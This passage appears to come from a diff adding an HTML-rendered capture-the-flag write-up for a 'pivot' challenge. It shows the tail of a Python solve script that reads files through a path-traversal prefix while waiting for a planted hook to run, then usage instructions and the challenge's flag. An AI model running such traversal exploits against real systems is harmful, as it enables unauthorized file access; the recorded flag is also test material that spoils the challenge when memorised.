+    <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+
+    <span class="c1"># 4. Attente du passage de restore.py (toutes les 15 s) puis lecture</span>
+    <span class="n">flag</span> <span class="o">=</span> <span class="kc">None</span>
+    <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">25</span><span class="p">):</span>
+        <span class="n">content</span> <span class="o">=</span> <span class="n">c</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="n">TRAV</span> <span class="o">+</span> <span class="s2">&quot;opt</span><span class="si">%2f</span><span class="s2">app</span><span class="si">%2f</span><span class="s2">files</span><span class="si">%2f</span><span class="s2">&quot;</span> <span class="o">+</span> <span class="n">out_name</span><span class="p">)</span>
+        <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;shellmates\{[^}]+\}&quot;</span><span class="p">,</span> <span class="n">content</span><span class="p">)</span>
+        <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+            <span class="n">flag</span> <span class="o">=</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+            <span class="k">break</span>
+        <span class="k">if</span> <span class="s2">&quot;not found&quot;</span> <span class="ow">not</span> <span class="ow">in</span> <span class="n">content</span> <span class="ow">and</span> <span class="s2">&quot;reading files&quot;</span> <span class="ow">in</span> <span class="n">content</span><span class="p">:</span>
+            <span class="c1"># contenu inattendu mais peut-être encore en cours</span>
+            <span class="k">pass</span>
+        <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mf">1.5</span><span class="p">)</span>
+
+    <span class="n">c</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+    <span class="k">if</span> <span class="n">flag</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;</span><span class="se">\n</span><span class="s2">FLAG:&quot;</span><span class="p">,</span> <span class="n">flag</span><span class="p">)</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">&quot;[-] Le hook n&#39;a pas encore produit le flag (relancer).&quot;</span><span class="p">)</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<p>Usage:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>python3<span class="w"> </span>challenges/misc/pivot/solve.py<span class="w"> </span>&lt;instance_host&gt;</code></pre></div>
+<h2 id="en-the-flag">The flag</h2>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{r34d_f3tch_p1v0t_z1p_sl1p_r00t}</code></pre></div>
       </div>
 
       <div class="article-end">
